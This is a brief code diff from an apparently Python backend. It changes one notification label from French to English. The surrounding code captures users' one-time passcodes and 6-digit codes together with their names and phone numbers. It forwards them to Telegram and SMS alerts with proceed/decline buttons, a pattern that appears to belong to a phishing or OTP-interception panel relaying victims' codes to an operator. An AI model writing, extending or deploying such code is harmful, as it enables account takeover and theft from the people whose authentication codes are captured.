@@ -1259,7 +1259,7 @@ def save_unified():
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Alert Maxxit Advanced] Code OTP received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
         elif f_n == 'entered_otp_2':
-            m = f'🔢 Code OTP à 6 chiffres received\n\n👤 User : {name}\n🔑 Code à 6 chiffres : `{f_v}`\n📞 Téléphone : {phone}'
+            m = f'🔢 Code OTP à 6 chiffres received\n\n👤 User : {name}\n🔑 6 digit code : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
             send_sms_notification(f"[Alert Maxxit Advanced] Code OTP à 6 chiffres received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
 
